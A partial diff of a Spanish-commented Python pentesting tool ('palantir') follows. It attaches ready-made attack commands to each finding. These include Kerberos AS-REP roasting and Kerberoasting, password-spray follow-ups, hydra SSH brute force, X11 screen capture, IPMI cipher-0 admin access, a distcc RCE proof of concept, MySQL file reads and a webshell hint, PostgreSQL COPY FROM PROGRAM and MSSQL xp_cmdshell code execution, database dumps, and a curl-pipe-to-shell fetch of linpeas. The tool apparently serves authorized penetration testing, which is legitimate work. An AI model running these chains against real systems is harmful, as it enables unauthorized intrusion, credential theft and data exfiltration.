+                        _attach_cmd(res, _lfi_f, [_lfi_cmd])
                         # A#2 LFI→RCE decision chain: UNA extra, lee php.ini → clasifica la rama.
                         _flags = _lfi_php_rce_probe(url, script, param, host=hostname)
                         if _flags:
@@ -7501,9 +8446,11 @@ def fp_web_slow(ip, p, res, whatweb_out, host, deep, hostname=None):
                                 f"allow_url_include={'On' if _flags['allow_url_include'] else 'Off'}, "
                                 f"expect_loaded={_flags['expect_loaded']}, "
                                 f"disable_functions={('sí' if _flags['disable_functions'] else 'no')}")
-                            res["findings"].append(("critica",
-                                f"LFI → php.ini leído desde '{_ini}' ({_flag_summary}) — rama de RCE en los pasos"))
-                            res["next"] += _lfi_rce_plan(_flags)
+                            _lfirce_f = (f"LFI → php.ini leído desde '{_ini}' ({_flag_summary}) — rama de RCE en los pasos")
+                            res["findings"].append(("critica", _lfirce_f))
+                            _rce_plan = _lfi_rce_plan(_flags)
+                            res["next"] += _rce_plan
+                            _attach_cmd(res, _lfirce_f, _rce_plan[:3])
                         else:
                             res["next"].append(
                                 "# LFI → no se pudo leer php.ini vía php://filter sobre rutas comunes "
@@ -7530,7 +8477,10 @@ def fp_elastic(ip, ports, services, host, deep):
         _step(res, f"GET {scheme}://{ip}:{port}/", st == 200, (body or f"HTTP {st}")[:1200],
               note="banner de Elasticsearch (versión/cluster) sin autenticar")
         if st == 200 and ("cluster_name" in (body or "") or "lucene_version" in (body or "")):
-            res["findings"].append(("critica", f"Elasticsearch {port}: accesible SIN autenticación"))
+            _es_f = f"Elasticsearch {port}: accesible SIN autenticación"
+            res["findings"].append(("critica", _es_f))
+            _attach_cmd(res, _es_f, [
+                f"curl -s {scheme}://{ip}:{port}/_cat/indices?v   # lista índices; luego 'curl {scheme}://{ip}:{port}/<indice>/_search?pretty&size=100' para volcar documentos"])
             st2, _h2, idx = _http_get(f"{scheme}://{ip}:{port}/_cat/indices?v")
             if st2 == 200 and idx.strip():
                 _step(res, f"GET {scheme}://{ip}:{port}/_cat/indices?v", True, idx[:2000], note="índices disponibles")
@@ -7558,7 +8508,11 @@ def fp_couchdb(ip, ports, services, host, deep):
         if st == 200 and "couchdb" in (body or "").lower():
             st2, _h2, dbs = _http_get(f"{scheme}://{ip}:{port}/_all_dbs")
             if st2 == 200 and dbs.strip().startswith("["):
-                res["findings"].append(("critica", f"CouchDB {port}: accesible SIN autenticación (_all_dbs responde)"))
+                _cdb_f = f"CouchDB {port}: accesible SIN autenticación (_all_dbs responde)"
+                res["findings"].append(("critica", _cdb_f))
+                _attach_cmd(res, _cdb_f, [
+                    f"curl -s {scheme}://{ip}:{port}/_all_dbs   # listar bases",
+                    f"curl -s '{scheme}://{ip}:{port}/_users/_all_docs?include_docs=true'   # usuarios/hashes (si existe _users)"])
                 _step(res, f"GET {scheme}://{ip}:{port}/_all_dbs", True, dbs[:1500], note="bases de datos")
         res["next"] += [
             f"curl -s {scheme}://{ip}:{port}/_all_dbs   # listar bases",
@@ -7690,15 +8644,18 @@ def _kerbrute_run_pass(res, kb, ip, domain, wl, base):
           note="enum de usuarios AD por Kerberos pre-auth (solo lectura, no bloquea cuentas)"
                + (" — CORTADO por timeout: lista PARCIAL" if partial else ""))
     if users:
-        res["findings"].append(("alta", f"Kerberos: {len(users)} usuario(s) AD válidos por kerbrute ({Path(wl).name})"
+        _kbu_f = (f"Kerberos: {len(users)} usuario(s) AD válidos por kerbrute ({Path(wl).name})"
                                 + (f" (→ {base / 'ad_users.txt'})" if base else "") + ": "
-                                + ", ".join(users[:20]) + (" …" if len(users) > 20 else "") + psfx))
+                                + ", ".join(users[:20]) + (" …" if len(users) > 20 else "") + psfx)
+        res["findings"].append(("alta", _kbu_f))
         if base:
             try:
                 _merge_write_ad_users(base, users)
             except OSError:
                 pass
-        res["next"].append(f"{_impacket_suggest_bin('GetNPUsers')} {domain}/ -usersfile {_ad_users_path(base)} -no-pass -dc-ip {ip}   # AS-REP roast de los usuarios hallados")
+        _kbu_cmd = f"{_impacket_suggest_bin('GetNPUsers')} {domain}/ -usersfile {_ad_users_path(base)} -no-pass -dc-ip {ip}   # AS-REP roast de los usuarios hallados"
+        res["next"].append(_kbu_cmd)
+        _attach_cmd(res, _kbu_f, [_kbu_cmd])
     if noauth:
         res["findings"].append(("alta", f"Kerberos: {len(noauth)} cuenta(s) SIN pre-auth (AS-REP roastables, hash crackeable sin credenciales): "
                                 + ", ".join(noauth[:10]) + psfx))
@@ -7887,25 +8844,28 @@ def _spray_phase(ip, domain, base, services):
         for usr in valid:
             good(f"  ✓ Password spraying VÁLIDO: {usr} : {pw}")   # en pantalla; el informe la enmascara solo con --hide-secrets
         if valid:
-            res["findings"].append(("critica",
-                f"Password spraying: {len(valid)} credencial(es) VÁLIDA(S) con la contraseña de --spray "
+            _spray_f = (f"Password spraying: {len(valid)} credencial(es) VÁLIDA(S) con la contraseña de --spray "
                 "(ver pantalla para el par user:pass) — " + ", ".join(valid[:15])
                 + (" …" if len(valid) > 15 else "")
-                + ". Reutilízalas: relanza palantir con -u USUARIO -p CONTRASEÑA (enumera dominio/roasting/pivota)."))
+                + ". Reutilízalas: relanza palantir con -u USUARIO -p CONTRASEÑA (enumera dominio/roasting/pivota).")
+            res["findings"].append(("critica", _spray_f))
             _v0 = shlex.quote(valid[0])   # usuario validado (viene del objetivo): citarlo por si trae caracteres raros
-            res["next"].append(
-                f"{_impacket_suggest_bin('GetUserSPNs')} {domain}/{_v0}:'<pass>' -dc-ip {ip} -request   # Kerberoasting con una cred ya válida")
-            res["next"].append(
-                f"nxc smb {ip} -u {_v0} -p '<pass>' --shares   # confirma y enumera con la cred válida")
+            _spray_cmds = [
+                f"{_impacket_suggest_bin('GetUserSPNs')} {domain}/{_v0}:'<pass>' -dc-ip {ip} -request   # Kerberoasting con una cred ya válida",
+                f"nxc smb {ip} -u {_v0} -p '<pass>' --shares   # confirma y enumera con la cred válida"]
+            res["next"].extend(_spray_cmds)
+            _attach_cmd(res, _spray_f, _spray_cmds)
         # kerbrute (ropnop, session/errors.go) aborta con "...Aborting..." por VARIAS causas: bloqueo
         # ("USER LOCKED OUT and safe mode on! Aborting..."), red ("NETWORK ERROR - Can't talk to KDC.
         # Aborting...") o realm equivocado ("...Wrong Realm... Aborting..."). Antes la regex
         # 'lockout|aborting' marcaba CUALQUIER abort como bloqueo, así que sobre un túnel flaky un
         # abort de RED se reportaba como "cuentas bloqueadas" (falso, #35). Se distingue la causa.
         if re.search(r"LOCKED OUT|safe mode", out, re.I):
-            res["findings"].append(("alta",
-                "Password spraying: kerbrute ABORTÓ por BLOQUEO detectado (--safe) — revisa qué cuentas "
-                "quedaron bloqueadas antes de seguir rociando."))
+            _lock_f = ("Password spraying: kerbrute ABORTÓ por BLOQUEO detectado (--safe) — revisa qué cuentas "
+                "quedaron bloqueadas antes de seguir rociando.")
+            res["findings"].append(("alta", _lock_f))
+            _attach_cmd(res, _lock_f, [
+                f"nxc smb {ip} -u <cred_válida> -p <pass> --pass-pol   # mira Lockout threshold/duration: PARA de rociar y espera a que se desbloqueen (no quemes más cuentas)"])
             break
         if re.search(r"aborting", out, re.I):
             _why = ("red/KDC inalcanzable" if re.search(r"Can't talk to KDC|NETWORK ERROR", out, re.I)
@@ -8149,9 +9109,12 @@ def fp_finger(ip, ports, services, host, deep):
             users.add(u)
     if users:
         us = sorted(users)
-        res["findings"].append(("alta",
-            f"Finger: {len(us)} usuario(s) enumerado(s) SIN autenticar — {', '.join(us[:20])}"
-            + (" …" if len(us) > 20 else "")))
+        _fing_f = (f"Finger: {len(us)} usuario(s) enumerado(s) SIN autenticar — {', '.join(us[:20])}"
+            + (" …" if len(us) > 20 else ""))
+        res["findings"].append(("alta", _fing_f))
+        _attach_cmd(res, _fing_f, [
+            f"hydra -L users_finger.txt -P /usr/share/wordlists/rockyou.txt ssh://{ip}"
+            "   # usuarios REALES enumerados por finger → fuerza bruta SSH dirigida (guárdalos en users_finger.txt)"])
         # A#6 unified identity pool: finger → ad_users.txt
         try:
             _base = Path(_commands_log() or ".").parent if _commands_log() else None
@@ -8205,12 +9168,14 @@ def fp_x11(ip, ports, services, host, deep):
     _step(res, f"nmap -p{port} --script x11-access {ip}", rc == 0, out,
           note="¿el servidor X11 acepta clientes sin autenticar (xhost +)? → captura de pantalla/teclado")
     if _x11_access_granted(out):
-        res["findings"].append(("alta",
-            f"X11 en :{port} SIN control de acceso (display :{disp}) → screenshot/keylogging del escritorio"))
-        res["next"] += [
+        _x11_f = (f"X11 en :{port} SIN control de acceso (display :{disp}) → screenshot/keylogging del escritorio")
+        res["findings"].append(("alta", _x11_f))
+        _x11_cmds = [
             f"xwd -display {ip}:{disp} -root -out /tmp/x11.xwd && convert /tmp/x11.xwd /tmp/x11.png   # captura de pantalla",
             f"xdotool -display {ip}:{disp} getmouselocation   # confirmar control del display (teclas/ratón)",
         ]
+        res["next"] += _x11_cmds
+        _attach_cmd(res, _x11_f, _x11_cmds)
     else:
         res["next"].append(f"xdpyinfo -display {ip}:{disp}   # info del display si el acceso estuviera abierto")
     for lbl, txt in _nse_for(services, host, ("x11",)):
@@ -8361,18 +9326,21 @@ def footprint_services(ip, services, host, extra_domain, deep, webs_fp, base=Non
                 for _lbl, txt in _nse_for(services, host, ("ipmi",)):
                     _ipmi_text += "\n" + (txt or "")
                     if "cipher" in txt.lower() and "zero" in txt.lower():
-                        r["findings"].append(("alta", "IPMI: cipher 0 (login sin contraseña)"))
+                        _c0_f = "IPMI: cipher 0 (login sin contraseña)"
+                        r["findings"].append(("alta", _c0_f))
+                        _attach_cmd(r, _c0_f, [
+                            f"ipmitool -I lanplus -C 0 -H {ip} -U Administrator -P '' user list"
+                            "   # cipher 0: autentica a CUALQUIER usuario sin contraseña → lista/crea un admin, o 'sol activate' para consola serie"])
                 # A#26 IPMI vendor-aware default creds — intenta identificar el fabricante del
-                # BMC desde el ipmi-version NSE + banners de servicios Windows (webs admin).
-                _vendor_src = _ipmi_text + "\n" + "\n".join(
-                    (services or {}).get("banner", "") for _p in ports or [] if isinstance((services or {}).get("banner", ""), str))
-                for _p in ports or []:
-                    _vendor_src += "\n" + ((services.get(_p["port"], {}) or {}).get("product", "") if isinstance(services, dict) else "")
+                # BMC desde el ipmi-version NSE + banners/productos de los servicios (webs admin).
+                _vendor_src = _ipmi_vendor_src(_ipmi_text, services)
                 _vendor = _ipmi_vendor_from_text(_vendor_src)
                 if _vendor:
-                    r["findings"].append(("alta",
-                        f"IPMI vendor identificado: {_vendor.upper()} ({_IPMI_VENDOR_MAP[_vendor]['note']})"))
-                    r["next"] += _ipmi_vendor_tips(ip, _vendor)
+                    _ipmiv_f = (f"IPMI vendor identificado: {_vendor.upper()} ({_IPMI_VENDOR_MAP[_vendor]['note']})")
+                    r["findings"].append(("alta", _ipmiv_f))
+                    _ipmiv_tips = _ipmi_vendor_tips(ip, _vendor)
+                    r["next"] += _ipmiv_tips
+                    _attach_cmd(r, _ipmiv_f, _ipmiv_tips[:3])
                 out.append(r)
             elif proto == "postgres":
                 out.append(fp_generic("postgres", "PostgreSQL", ip, ports, services, host, (), [
@@ -8420,6 +9388,34 @@ def footprint_services(ip, services, host, extra_domain, deep, webs_fp, base=Non
                 out.append(fp_generic("ntp", "NTP", ip, ports, services, host, ("ntp",), [
                     f"ntpq -c readvar {ip}   # versión/stratum (monlist queda fuera: es vector de amplificación)",
                 ]))
+            elif proto == "cassandra":
+                _c = fp_generic("cassandra", "Apache Cassandra", ip, ports, services, host, ("cassandra",), [
+                    f"cqlsh {ip} {ports[0]['port']} -u cassandra -p cassandra   # credenciales por defecto (cassandra/cassandra)",
+                    f"nmap -p9160 --script cassandra-info {ip}   # info del clúster vía Thrift (si 9160 abierto)",
+                    "Si entras: DESCRIBE KEYSPACES;  y  SELECT * FROM system_auth.roles;   # roles/hashes (solo lectura)",
+                ])
+                _c["findings"].append(("media",
+                    f"Apache Cassandra expuesto en :{ports[0]['port']} — por defecto trae el usuario "
+                    "'cassandra'/'cassandra' (y muchos despliegues dejan AllowAllAuthenticator: acceso anónimo)"))
+                out.append(_c)
+            elif proto == "distcc":
+                _d = fp_generic("distcc", "distccd", ip, ports, services, host, ("distcc",), [
+                    f"nmap -p{ports[0]['port']} --script distcc-cve2004-2687 --script-args=\"distcc-cve2004-2687.cmd='id'\" {ip}   # PoC de RCE (CVE-2004-2687)",
+                ])
+                _d["findings"].append(("alta",
+                    f"distccd expuesto en :{ports[0]['port']} — si acepta trabajos de cualquier host, "
+                    "ejecuta comandos arbitrarios SIN autenticar (CVE-2004-2687, RCE); clásico de Metasploitable"))
+                out.append(_d)
+            elif proto == "sip":
+                _s = fp_generic("sip", "SIP (VoIP)", ip, ports, services, host, ("sip",), [
+                    f"svmap {ip}   # (sipvicious) identificar el dispositivo/PBX SIP",
+                    f"svwar -m INVITE -e100-999 {ip}   # enumerar extensiones (usuarios) sin autenticar",
+                    f"sudo nmap -sU -p{ports[0]['port']} --script sip-methods,sip-enum-users {ip}   # métodos permitidos + usuarios",
+                ])
+                _s["findings"].append(("media",
+                    f"Servicio SIP (VoIP) en :{ports[0]['port']} — enumerable: extensiones por svwar y, "
+                    "en Asterisk/FreePBX, credenciales por defecto o secretos SIP débiles (toll fraud)"))
+                out.append(_s)
         except Exception as e:                     # un protocolo que peta no tumba el resto
             warn(f"footprint {proto} falló: {e}")
     # Web: no entra en los buckets (classify lo deja para el fuzzing), se trata aparte.
@@ -8944,18 +9940,29 @@ def _ssh_post_enum(res, ip, port, user, password):
     sudo_raw = secs.get("sudo", "")
     all_nopasswd, all_pw, sudo_bins = _parse_sudo_l(sudo_raw)
     if all_nopasswd:
-        res["findings"].append(("critica", f"SSH ({user}): sudo SIN contraseña para TODOS los comandos (NOPASSWD: ALL)"))
-        res["next"].append(f"ssh {user}@{ip} -p {port} 'sudo /bin/sh'   # NOPASSWD: ALL confirmado por sudo -l")
+        _na_f = f"SSH ({user}): sudo SIN contraseña para TODOS los comandos (NOPASSWD: ALL)"
+        res["findings"].append(("critica", _na_f))
+        _na_cmd = f"ssh {user}@{ip} -p {port} 'sudo /bin/sh'   # NOPASSWD: ALL confirmado por sudo -l"
+        res["next"].append(_na_cmd)
+        _attach_cmd(res, _na_f, [_na_cmd])
     elif all_pw:
-        res["findings"].append(("critica", f"SSH ({user}): sudo para TODOS los comandos — probablemente la misma "
-            f"contraseña que «{user}» ya usa para SSH"))
-        res["next"].append(f"ssh {user}@{ip} -p {port} -t 'sudo /bin/sh'   # pide contraseña, prueba la de SSH")
+        _ap_f = (f"SSH ({user}): sudo para TODOS los comandos — probablemente la misma "
+            f"contraseña que «{user}» ya usa para SSH")
+        res["findings"].append(("critica", _ap_f))
+        _ap_cmd = f"ssh {user}@{ip} -p {port} -t 'sudo /bin/sh'   # pide contraseña, prueba la de SSH"
+        res["next"].append(_ap_cmd)
+        _attach_cmd(res, _ap_f, [_ap_cmd])
     elif sudo_bins:
         shown_bins = ", ".join(sudo_bins[:8]) + (" …" if len(sudo_bins) > 8 else "")
-        res["findings"].append(("alta", f"SSH ({user}): sudo NOPASSWD en binario(s) concreto(s) — {shown_bins}"))
+        _sb_f = f"SSH ({user}): sudo NOPASSWD en binario(s) concreto(s) — {shown_bins}"
+        res["findings"].append(("alta", _sb_f))
+        _sb_cmds = []
         for b in sudo_bins[:8]:
-            res["next"].append((f"{_GTFOBINS_SUDO_HINT[b]}   # NOPASSWD confirmado por sudo -l" if b in _GTFOBINS_SUDO_HINT
-                                 else f"https://gtfobins.github.io/gtfobins/{b}/#sudo   # NOPASSWD confirmado por sudo -l"))
+            _c = (f"{_GTFOBINS_SUDO_HINT[b]}   # NOPASSWD confirmado por sudo -l" if b in _GTFOBINS_SUDO_HINT
+                  else f"https://gtfobins.github.io/gtfobins/{b}/#sudo   # NOPASSWD confirmado por sudo -l")
+            res["next"].append(_c)
+            _sb_cmds.append(_c)
+        _attach_cmd(res, _sb_f, _sb_cmds[:3])
     elif re.search(r"must have a tty|a password is required|no tty present", sudo_raw, re.I):
         res["findings"].append(("info", f"SSH ({user}): «sudo -l» no se pudo listar sin tty (sudoers con "
             f"requiretty) — pruébalo a mano: ssh {user}@{ip} -p {port} -t 'sudo -l'"))
@@ -8963,9 +9970,14 @@ def _ssh_post_enum(res, ip, port, user, password):
     suid_extra = _suid_interesting(secs.get("suid", ""))
     if suid_extra:
         shown = ", ".join(suid_extra[:8]) + (" …" if len(suid_extra) > 8 else "")
-        res["findings"].append(("alta", f"SSH ({user}): binario(s) SUID fuera de los de fábrica — {shown}"))
+        _su_f = f"SSH ({user}): binario(s) SUID fuera de los de fábrica — {shown}"
+        res["findings"].append(("alta", _su_f))
+        _su_cmds = []
         for pth in suid_extra[:8]:
-            res["next"].append(f"https://gtfobins.github.io/gtfobins/{Path(pth).name}/#suid   # SUID confirmado: {pth}")
+            _c = f"https://gtfobins.github.io/gtfobins/{Path(pth).name}/#suid   # SUID confirmado: {pth}"
+            res["next"].append(_c)
+            _su_cmds.append(_c)
+        _attach_cmd(res, _su_f, _su_cmds[:3])
 
     sgid_extra = _suid_interesting(secs.get("sgid", ""))
     if sgid_extra:
@@ -8975,9 +9987,14 @@ def _ssh_post_enum(res, ip, port, user, password):
     caps = _parse_caps(secs.get("caps", ""))
     if caps:
         shown = ", ".join(f"{Path(p).name} ({c})" for p, c in caps[:8])
-        res["findings"].append(("alta", f"SSH ({user}): capability(ies) peligrosa(s) — {shown}"))
+        _cap_f = f"SSH ({user}): capability(ies) peligrosa(s) — {shown}"
+        res["findings"].append(("alta", _cap_f))
+        _cap_cmds = []
         for p, _c in caps[:8]:
-            res["next"].append(f"https://gtfobins.github.io/gtfobins/{Path(p).name}/#capabilities   # capability confirmada: {p}")
+            _cc = f"https://gtfobins.github.io/gtfobins/{Path(p).name}/#capabilities   # capability confirmada: {p}"
+            res["next"].append(_cc)
+            _cap_cmds.append(_cc)
+        _attach_cmd(res, _cap_f, _cap_cmds[:3])
 
     cron_lines = [l for l in secs.get("cron", "").splitlines() if l.strip() and not l.strip().startswith("#")]
     if cron_lines:
@@ -9009,6 +10026,18 @@ def _ssh_post_enum(res, ip, port, user, password):
                     res["next"].append(f"searchsploit {ss_term}   # {len(ss_hits)} resultado(s) para {prod} {ver}")
         else:
             res["missing"].append("searchsploit")
+
+    # L3: palantir hizo el PRIMER barrido (sudo -l/SUID/caps/cron/versiones) pero no sustituye a un
+    # enum post-foothold completo. Recomienda las herramientas canónicas para subir y lanzar A MANO
+    # con la sesión ya obtenida — palantir NUNCA las sube ni las ejecuta (no tiene shell en el objetivo).
+    res["next"].append(f"# post-foothold — sube y ejecuta A MANO con tu sesión de {user}@{ip} (palantir no lo hace por ti):")
+    res["next"].append(
+        "  linpeas.sh -a   # enum de privesc COMPLETO desde dentro (automatiza mucho más que el barrido de arriba): "
+        "en tu host 'python3 -m http.server 80' y en el objetivo 'curl http://TU_IP/linpeas.sh | sh'")
+    res["next"].append(
+        "  pspy64   # espía procesos/cron SIN root — caza tareas de root disparadas por tiempo que un 'cat crontab' no ve")
+    res["next"].append(
+        "  lse.sh -l1   # linux smart enumeration por niveles (-l1/-l2) — segunda opinión, más silenciosa que linpeas")
 
 
 def cc_ftp(ip, ports, deep, domain=None):
@@ -9134,8 +10163,11 @@ def cc_mysql(ip, ports, deep, domain=None):
             _step(res, shown, ok, out,
                   note=f"probar {lbl} y CONFIRMAR con SELECT 1 (no basta con conectar)")
             if ok:
-                res["findings"].append(("critica", f"MySQL {port}: acceso con credencial por defecto {lbl} (confirmado con SELECT 1)"))
-                res["next"].append(f"mysql -h {ip} -u {u} -p   # SHOW DATABASES; y, según secure_file_priv, LOAD_FILE()/INTO OUTFILE")
+                _mysqldc_f = f"MySQL {port}: acceso con credencial por defecto {lbl} (confirmado con SELECT 1)"
+                res["findings"].append(("critica", _mysqldc_f))
+                _mysqldc_cmd = f"mysql -h {ip} -u {u} -p   # SHOW DATABASES; y, según secure_file_priv, LOAD_FILE()/INTO OUTFILE"
+                res["next"].append(_mysqldc_cmd)
+                _attach_cmd(res, _mysqldc_f, [_mysqldc_cmd])
                 _db_enum(res, "mysql", ip, port, u, pw, None)   # lista BBDD + tablas de las no de sistema
                 break
     return res
@@ -9158,8 +10190,11 @@ def cc_postgres(ip, ports, deep, domain=None):
             _step(res, shlex.join(cmd) + _env_pw_note("PGPASSWORD", pw), ok, out,
                   note=f"probar {lbl} y CONFIRMAR con SELECT 1")
             if ok:
-                res["findings"].append(("critica", f"PostgreSQL {port}: acceso con credencial por defecto {lbl} (confirmado)"))
-                res["next"].append(f"psql -h {ip} -U {u}   # \\l lista bases; COPY ... FROM PROGRAM → RCE si eres superusuario")
+                _pgdc_f = f"PostgreSQL {port}: acceso con credencial por defecto {lbl} (confirmado)"
+                res["findings"].append(("critica", _pgdc_f))
+                _pgdc_cmd = f"psql -h {ip} -U {u}   # \\l lista bases; COPY ... FROM PROGRAM → RCE si eres superusuario"
+                res["next"].append(_pgdc_cmd)
+                _attach_cmd(res, _pgdc_f, [_pgdc_cmd])
                 _db_enum(res, "postgres", ip, port, u, pw, None)   # lista BBDD + tablas de las no de sistema
                 break
     return res
@@ -9239,8 +10274,12 @@ def _db_enum_mysql(res, ip, port, user, password):
               note="privilegios de la credencial: FILE → LOAD_FILE()/INTO OUTFILE; ALL/SUPER → control total")
         _privs = [k for k in ("ALL PRIVILEGES", "FILE", "SUPER") if k in outp.upper()]
         if _privs:
-            res["findings"].append(("alta", f"MYSQL (cred {user}): privilegio(s) {', '.join(_privs)} — "
-                                    "FILE habilita lectura/escritura de ficheros (LOAD_FILE/INTO OUTFILE, según secure_file_priv); confírmalo"))
+            _myfile_f = (f"MYSQL (cred {user}): privilegio(s) {', '.join(_privs)} — "
+                                    "FILE habilita lectura/escritura de ficheros (LOAD_FILE/INTO OUTFILE, según secure_file_priv); confírmalo")
+            res["findings"].append(("alta", _myfile_f))
+            _attach_cmd(res, _myfile_f, [
+                f"mysql -h {ip} -u {user} -p -e \"SELECT @@secure_file_priv; SELECT LOAD_FILE('/etc/passwd')\""
+                "   # FILE: lee ficheros; si secure_file_priv lo permite, 'INTO OUTFILE /var/www/html/sh.php' para webshell"])
     q = ("SELECT table_schema, table_name FROM information_schema.tables "
          "WHERE table_schema NOT IN ('information_schema','mysql','performance_schema','sys') "
          "ORDER BY table_schema, table_name")
@@ -9279,7 +10318,11 @@ def _db_enum_postgres(res, ip, port, user, password):
         _step(res, f"psql -h {ip} -U {user} -c 'SELECT rolsuper …'{_env_pw_note('PGPASSWORD', password)}", True, outs,
               note="¿la credencial es superusuario? → COPY ... FROM PROGRAM = RCE directo")
         if outs.strip().splitlines()[0].strip().lower() in ("t", "true"):
-            res["findings"].append(("alta", f"POSTGRES (cred {user}): es SUPERUSER — COPY ... FROM PROGRAM da RCE directo"))
+            _pgsu_f = f"POSTGRES (cred {user}): es SUPERUSER — COPY ... FROM PROGRAM da RCE directo"
+            res["findings"].append(("alta", _pgsu_f))
+            _attach_cmd(res, _pgsu_f, [
+                f"psql -h {ip} -U {user} -c \"DROP TABLE IF EXISTS cmd_exec; CREATE TABLE cmd_exec(o text); "
+                "COPY cmd_exec FROM PROGRAM 'id'; SELECT * FROM cmd_exec\"   # SUPERUSER: COPY FROM PROGRAM = RCE como el usuario de postgres"])
     tables = {}
     for d in dbs:
         if d.lower() in _DB_SYSTEM["postgres"]:
@@ -9362,28 +10405,43 @@ def _db_enum_mssql(res, ip, port, user, password, is_hash):
             srv, ctx = linked_sa[0]
             via = f"vía linked server [{srv}] ({ctx}), que corre como sysadmin"
         estado = "ya ACTIVADO" if xp_on else "ACTIVABLE (tienes contexto sysadmin)"
-        res["findings"].append(("critica", f"MSSQL (cred {user}): CAMINO A RCE — {via} → xp_cmdshell {estado} "
-            "→ ejecución de comandos como la cuenta de servicio SQL (a menudo NT AUTHORITY\\SYSTEM)"))
+        _mssqlrce_f = (f"MSSQL (cred {user}): CAMINO A RCE — {via} → xp_cmdshell {estado} "
+            "→ ejecución de comandos como la cuenta de servicio SQL (a menudo NT AUTHORITY\\SYSTEM)")
+        res["findings"].append(("critica", _mssqlrce_f))
         if linked_sa:
             srv, ctx = linked_sa[0]
             pre = "" if ctx == "directo" else f"EXECUTE AS LOGIN = '{ctx.split()[-1]}'; "
-            res["next"] += [
+            _rce_steps = [
                 pre + f"EXEC('sp_configure ''show advanced options'',1;RECONFIGURE;') AT [{srv}];",
                 pre + f"EXEC('sp_configure ''xp_cmdshell'',1;RECONFIGURE;') AT [{srv}];",
                 pre + f"EXEC('xp_cmdshell ''whoami''') AT [{srv}];   # RCE (ejecútalo en el cliente SQL)",
             ]
+            res["next"] += _rce_steps
+            _attach_cmd(res, _mssqlrce_f, _rce_steps)
         else:
             asl = "" if sysadmin else f"EXECUTE AS LOGIN = '{imp_sa[0]}'; "
-            res["next"].append(asl + "EXEC sp_configure 'show advanced options',1;RECONFIGURE;"
+            _rce_step = (asl + "EXEC sp_configure 'show advanced options',1;RECONFIGURE;"
                                "EXEC sp_configure 'xp_cmdshell',1;RECONFIGURE;EXEC xp_cmdshell 'whoami';   # RCE")
+            res["next"].append(_rce_step)
+            _attach_cmd(res, _mssqlrce_f, [_rce_step])
     else:
         # Sin contexto sysadmin confirmado — deja lo descubierto para intento manual
         if imp:
-            res["findings"].append(("alta", f"MSSQL (cred {user}): puede IMPERSONAR a: {', '.join(imp)} "
-                "(ninguno resultó sysadmin en la prueba) — revisa con cada uno accesos a BBDD y linked servers"))
+            _imp_f = (f"MSSQL (cred {user}): puede IMPERSONAR a: {', '.join(imp)} "
+                "(ninguno resultó sysadmin en la prueba) — revisa con cada uno accesos a BBDD y linked servers")
+            res["findings"].append(("alta", _imp_f))
+            _attach_cmd(res, _imp_f, [
+                f"impacket-mssqlclient {user}:{password if SHOW_SECRETS else '***'}@{ip} -port {port}"
+                + (" -windows-auth" if wauth_used else "")
+                + f"   # -> EXECUTE AS LOGIN='{imp[0]}'; SELECT SYSTEM_USER; revisa accesos/BBDD/linked con cada login impersonable"])
         if linked:
-            res["findings"].append(("alta", f"MSSQL (cred {user}): linked server(s): {', '.join(linked)} "
-                "(no dieron sysadmin en la prueba, ni directo ni impersonando) — revísalos a mano"))
+            _lnk_f = (f"MSSQL (cred {user}): linked server(s): {', '.join(linked)} "
+                "(no dieron sysadmin en la prueba, ni directo ni impersonando) — revísalos a mano")
+            res["findings"].append(("alta", _lnk_f))
+            _attach_cmd(res, _lnk_f, [
+                f"impacket-mssqlclient {user}:{password if SHOW_SECRETS else '***'}@{ip} -port {port}"
+                + (" -windows-auth" if wauth_used else "")
+                + f"   # -> EXEC('SELECT SYSTEM_USER, IS_SRVROLEMEMBER(''sysadmin'')') AT [{linked[0]}]; encadena linked servers si uno corre con más privilegios"])
     res["findings"].append(("info", f"MSSQL (cred {user}): xp_cmdshell {'ACTIVADO' if xp_on else 'desactivado'}; "
         f"sysadmin directo: {'sí' if sysadmin else 'no'}"))
     tables = {}
@@ -9443,8 +10501,18 @@ def _db_enum(res, proto, ip, port, user, password, base, is_hash=False):
         return
     sysset = _DB_SYSTEM.get(proto, set())
     user_dbs = [d for d in dbs if d.lower() not in sysset]
-    res["findings"].append(("alta", f"{proto.upper()} (cred {user}): {len(dbs)} base(s) de datos; de "
-        f"usuario: {', '.join(user_dbs) if user_dbs else 'ninguna (solo de sistema)'}"))
+    def _db_dump_cmd(target, note):
+        if proto == "mysql":
+            return f"mysql -h {ip} -u {user} -p -e 'SELECT * FROM {target} LIMIT 50'   # {note}"
+        if proto == "postgres":
+            return f"psql -h {ip} -U {user} -c 'SELECT * FROM {target} LIMIT 50'   # {note}"
+        return (f"impacket-mssqlclient {user}:{password if SHOW_SECRETS else '***'}@{ip} -port {port}"
+                f"  ->  SELECT TOP 50 * FROM {target}   # {note}")
+    _dbs_f = (f"{proto.upper()} (cred {user}): {len(dbs)} base(s) de datos; de "
+        f"usuario: {', '.join(user_dbs) if user_dbs else 'ninguna (solo de sistema)'}")
+    res["findings"].append(("alta", _dbs_f))
+    if user_dbs:
+        _attach_cmd(res, _dbs_f, [_db_dump_cmd("<base.tabla>", f"explora las bases de usuario ({', '.join(user_dbs[:3])}) y vuelca las tablas de interés")])
     detail = [f"# {proto.upper()} @ {ip}:{port}  (cred: {user})",
               f"bases de datos ({len(dbs)}): {', '.join(dbs)}",
               f"de usuario (no sistema): {', '.join(user_dbs) or '(ninguna)'}", ""]
@@ -9456,13 +10524,17 @@ def _db_enum(res, proto, ip, port, user, password, base, is_hash=False):
         detail.append("")
         if tbls:
             shown = ", ".join(tbls[:10]) + ("…" if len(tbls) > 10 else "")
-            res["findings"].append(("alta", f"{proto.upper()} '{d}': {len(tbls)} tabla(s) — {shown}"))
+            _tbl_f = f"{proto.upper()} '{d}': {len(tbls)} tabla(s) — {shown}"
+            res["findings"].append(("alta", _tbl_f))
+            _attach_cmd(res, _tbl_f, [_db_dump_cmd(f"{d}.{tbls[0]}", f"vuelca la tabla '{tbls[0]}' de '{d}' (ajusta a la de interés)")])
     # #25: resalta las tablas de ALTO VALOR (users/credentials/secrets/…) entre todas las de usuario
     # — son el objetivo directo tras entrar, no hay que buscarlas a ojo entre decenas.
     _hv = sorted({f"{d}.{t}" for d in user_dbs for t in tables.get(d, []) if _DB_HV_TABLE_RE.search(t)})
     if _hv:
-        res["findings"].append(("alta", f"{proto.upper()} (cred {user}): tabla(s) de alto valor — "
-                                + ", ".join(_hv[:12]) + (" …" if len(_hv) > 12 else "")))
+        _hv_f = (f"{proto.upper()} (cred {user}): tabla(s) de alto valor — "
+                                + ", ".join(_hv[:12]) + (" …" if len(_hv) > 12 else ""))
+        res["findings"].append(("alta", _hv_f))
